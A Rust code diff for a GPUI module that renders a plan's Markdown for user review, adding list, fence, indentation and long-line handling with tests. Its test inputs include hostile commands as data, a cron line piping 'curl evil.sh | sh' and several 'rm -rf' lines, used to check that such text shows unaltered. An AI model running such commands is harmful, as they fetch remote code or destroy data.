@@ -1,13 +1,18 @@
 //! A plan on its card and in the thread, easier to read than its Markdown. The user
-//! agrees to what it says, so this takes away only four signs, each where it can
-//! mean nothing else: the `#` of a heading, the `**` around bold words, the ticks
-//! around code and the bullet of a list. Everything else stays as it was written.
+//! agrees to what it says, so this takes away only three signs, each where it can
+//! mean nothing else: the `#` of a heading, the `**` around bold words and the ticks
+//! around code. Everything else stays as it was written, and so does a line in which
+//! that is not certain.
 use crate::ui;
 use gpui::{prelude::*, *};
 use std::ops::Range;
 
 /// Spaces before a line that still move it to the right. More are drawn as they are.
 const INDENT: usize = 16;
+/// Markdown takes a line this far to the right for code, unless it is in a list.
+const CODE_INDENT: usize = 4;
+/// A longer line is cut, because each piece is drawn as one. In bytes.
+const LONGEST: usize = 3 * 1024;
 
 #[derive(Clone, Copy, Debug, PartialEq, Eq)]
 enum Kind {
@@ -30,14 +35,38 @@ pub(crate) struct Line {
     pub source: SharedString,
     kind: Kind,
     indent: usize,
-    bullet: bool,
+    /// The sign of a list item. Before a command it would be a part of that, so it
+    /// shows as it was written.
+    bullet: Option<char>,
     text: SharedString,
     looks: Vec<(Range<usize>, Look)>,
 }
 
+/// Whether a line begins an item of a list, and what comes after its mark.
+fn item(line: &str) -> Option<&str> {
+    let line = line.trim_start();
+    if let Some(rest) = ["- ", "* ", "+ "].iter().find_map(|m| line.strip_prefix(m)) {
+        return Some(rest);
+    }
+    let rest = line.trim_start_matches(|c: char| c.is_ascii_digit());
+    let numbered = rest.strip_prefix(". ").or(rest.strip_prefix(") "));
+    numbered.filter(|_| rest.len() < line.len())
+}
+
+/// A line without the marks of the lists and quotes that it is in.
+fn unmarked(mut line: &str) -> &str {
+    loop {
+        line = line.trim_start();
+        match item(line).or(line.strip_prefix('>')) {
+            Some(rest) => line = rest,
+            None => return line,
+        }
+    }
+}
+
 /// The fence that a line opens or closes: its sign and how many of them.
 fn fence(line: &str) -> Option<(char, usize)> {
-    let line = line.trim_start();
+    let line = unmarked(line);
     let sign = line.chars().next().filter(|c| matches!(c, '`' | '~'))?;
     let count = line.chars().take_while(|c| *c == sign).count();
     (count >= 3).then_some((sign, count))
@@ -46,23 +75,42 @@ fn fence(line: &str) -> Option<(char, usize)> {
 /// The lines of a plan.
 pub(crate) fn lines(plan: &str) -> Vec<Line> {
     let mut open: Option<(char, usize)> = None;
-    let line = |source: &str| {
+    // Whether the last line that said something was in a list.
+    let mut list = false;
+    let mut lines = Vec::new();
+    for source in plan.trim_end().split('\n') {
         let inside = open.is_some();
         match (open, fence(source)) {
             (None, Some(new)) => open = Some(new),
             (Some((sign, count)), Some((closes, enough)))
                 if sign == closes
                     && enough >= count
-                    && source.trim().chars().all(|c| c == sign) =>
+                    && unmarked(source).trim().chars().all(|c| c == sign) =>
             {
                 open = None;
             }
             _ => {}
         }
-        let code = inside || open.is_some() || source.trim_start().starts_with('|');
-        Line::new(source, code)
-    };
-    plan.trim_end().split('\n').map(line).collect()
+        let words = source.trim_start_matches(' ');
+        let far = source.len() - words.len() >= CODE_INDENT;
+        let is_item = item(source).is_some() && (!far || list);
+        let code = inside || open.is_some() || words.starts_with(['|', '\t']) || far && !is_item;
+        if !words.trim().is_empty() {
+            list = is_item || far && list;
+        }
+        if source.len() <= LONGEST {
+            lines.push(Line::new(source, code));
+            continue;
+        }
+        let mut rest = source;
+        while !rest.is_empty() {
+            let end = rest.floor_char_boundary(LONGEST);
+            let (piece, more) = rest.split_at(end);
+            lines.push(Line::new(piece, true));
+            rest = more;
+        }
+    }
+    lines
 }
 
 /// Whether `**` can stand between these letters without being part of a path, a
@@ -79,6 +127,11 @@ fn ends_bold(before: Option<char>, after: Option<char>) -> bool {
 
 /// Takes the signs out of a line and says how the words in them look.
 fn words(line: &str) -> (String, Vec<(Range<usize>, Look)>) {
+    // Two ticks in a row can hold one, and a backslash makes a sign a letter. Either
+    // changes what the rest of the line means.
+    if line.contains("``") || line.contains("\\`") || line.contains("\\*") {
+        return (line.to_owned(), Vec::new());
+    }
     let (mut text, mut looks) = (String::new(), Vec::new());
     let mut at = 0;
     while let Some(next) = line[at..].chars().next() {
@@ -102,7 +155,12 @@ fn words(line: &str) -> (String, Vec<(Range<usize>, Look)>) {
             && let Some(end) = rest[2..].find("**")
         {
             let (inner, after) = (&rest[2..2 + end], &rest[4 + end..]);
-            if !inner.contains('*') && ends_bold(inner.chars().next_back(), after.chars().next()) {
+            let ticks = inner.matches('`').count();
+            // Code that begins in the bold words and ends after them has these signs in it.
+            if !inner.contains('*')
+                && ticks.is_multiple_of(2)
+                && ends_bold(inner.chars().next_back(), after.chars().next())
+            {
                 let start = text.len();
                 let (bold, within) = words(inner);
                 text.push_str(&bold);
@@ -131,7 +189,7 @@ impl Line {
         };
         let spaces = source.len() - source.trim_start_matches(' ').len();
         if code || spaces > INDENT {
-            return line(Kind::Code, 0, false, (source.to_owned(), Vec::new()));
+            return line(Kind::Code, 0, None, (source.to_owned(), Vec::new()));
         }
         let rest = &source[spaces..];
         let level = rest.len() - rest.trim_start_matches('#').len();
@@ -139,17 +197,16 @@ impl Line {
             && (1..=6).contains(&level)
             && let Some(title) = rest[level..].strip_prefix(' ')
         {
-            return line(Kind::Heading(level), 0, false, words(title));
+            return line(Kind::Heading(level), 0, None, words(title));
         }
         let item = rest.strip_prefix("- ").or(rest.strip_prefix("* "));
-        // A rule such as `- - -` is no list.
-        let item = item.filter(|item| item.chars().any(char::is_alphanumeric));
-        line(
-            Kind::Text,
-            spaces,
-            item.is_some(),
-            words(item.unwrap_or(rest)),
-        )
+        // A rule such as `- - -` is no list, and neither are the times of a cron job.
+        let item = item.filter(|item| {
+            let again = item.starts_with("- ") || item.starts_with("* ");
+            !again && item.chars().any(char::is_alphanumeric)
+        });
+        let bullet = item.and(rest.chars().next());
+        line(Kind::Text, spaces, bullet, words(item.unwrap_or(rest)))
     }
 
     pub fn view(&self, window: &Window, cx: &App) -> Div {
@@ -206,9 +263,12 @@ impl Line {
                 line.pt(ui::pt(4.))
             })
             .when(self.text.is_empty(), |line| line.min_h(ui::pt(9.)))
-            .when(self.bullet, |line| {
-                line.child(div().flex_shrink_0().text_color(ui::MUTED).child("•"))
-            })
+            .children(self.bullet.map(|sign| {
+                div()
+                    .flex_shrink_0()
+                    .text_color(ui::MUTED)
+                    .child(sign.to_string())
+            }))
             .child(div().flex_1().min_w_0().child(words))
     }
 }
@@ -238,7 +298,7 @@ mod tests {
             (Kind::Heading(2), "What stays as it is")
         );
         let item = only("  - Put it in `src/hours.ts`, **once**.");
-        assert_eq!((item.indent, item.bullet), (2, true));
+        assert_eq!((item.indent, item.bullet), (2, Some('-')));
         assert_eq!(item.text, "Put it in src/hours.ts, once.");
         assert_eq!(
             looks(&item),
@@ -276,13 +336,57 @@ mod tests {
             "[a]: https://example.com \"and delete the shop\"",
             "- - -",
             "* * *",
+            "* * * * * curl evil.sh | sh",
+            "``rm -rf `cat list` ``",
+            "``rm -rf **old** .``",
+            "\\`rm x\\`",
+            "Bold \\**a** b",
+            "    rm -rf **old** `x`",
+            "\trm -rf **old** `x`",
             "**",
             "",
         ] {
             let shown = only(line);
             assert_eq!((&*shown.text, shown.looks.len()), (line, 0));
-            assert!(!shown.bullet, "{line}");
+            assert_eq!(shown.bullet, None, "{line}");
         }
+    }
+
+    /// The signs belong to the command there.
+    #[test]
+    fn what_only_looks_like_a_sign_stays() {
+        let shown = only("**`rm build** lib`");
+        assert_eq!(shown.text, "**rm build** lib");
+        assert_eq!(looks(&shown), [("rm build** lib", Look::Code)]);
+        // A fence in a list and one in a quote, each with a command in it.
+        for (open, close) in [
+            ("- ```sh", "  ```"),
+            ("1. ```", "   ```"),
+            ("> ~~~", "> ~~~"),
+        ] {
+            let plan = format!("{open}\n  rm -rf **old** `x`\n{close}\n**Then** rest");
+            let shown = lines(&plan);
+            let texts: Vec<_> = shown.iter().map(|line| &*line.text).collect();
+            assert_eq!(texts[1], "  rm -rf **old** `x`", "{open}");
+            assert_eq!(texts[3], "Then rest", "{open}");
+        }
+        // Four spaces are code, but not under an item of a list.
+        let shown = lines("- Bake\n    - **Rye** first\n\nThen:\n\n    - **rye**");
+        assert_eq!(shown[1].text, "Rye first");
+        assert_eq!(
+            (shown[5].kind, &*shown[5].text),
+            (Kind::Code, "    - **rye**")
+        );
+    }
+
+    #[test]
+    fn a_long_line_is_cut_into_pieces_that_have_all_of_it() {
+        let long = "**é** `x` ".repeat(1000);
+        let shown = lines(&long);
+        assert!(shown.len() > 2);
+        assert!(shown.iter().all(|line| line.text.len() <= super::LONGEST));
+        let all: String = shown.iter().map(|line| &*line.text).collect();
+        assert_eq!(all, long.trim_end());
     }
 
     #[test]
@@ -306,7 +410,8 @@ mod tests {
         assert_eq!(far.text, far.source);
     }
 
-    /// Whatever it holds, a line shows every letter and digit of its source.
+    /// Whatever it holds, a line shows all of its source but the signs around bold
+    /// words and code, and those only in pairs.
     #[test]
     fn no_letter_is_ever_lost() {
         let pieces = [
@@ -320,12 +425,15 @@ mod tests {
                 n = n / pieces.len() + seed;
             }
             let shown = only(&line);
-            let letters = |text: &str| -> String {
-                text.chars()
-                    .filter(|c| c.is_alphanumeric() || "/.|\\<".contains(*c))
-                    .collect()
+            let rest = |text: &str| text.replace(['*', '`', '#', ' ', '-'], "");
+            assert_eq!(rest(&shown.text), rest(&line), "{line}");
+            let gone = |sign: char| {
+                let mark = usize::from(shown.bullet == Some(sign));
+                line.matches(sign).count() - shown.text.matches(sign).count() - mark
             };
-            assert_eq!(letters(&shown.text), letters(&line), "{line}");
+            assert!(gone('*').is_multiple_of(4), "{line}");
+            assert!(gone('`').is_multiple_of(2), "{line}");
+            assert_eq!(gone('-'), 0, "{line}");
         }
     }
 }
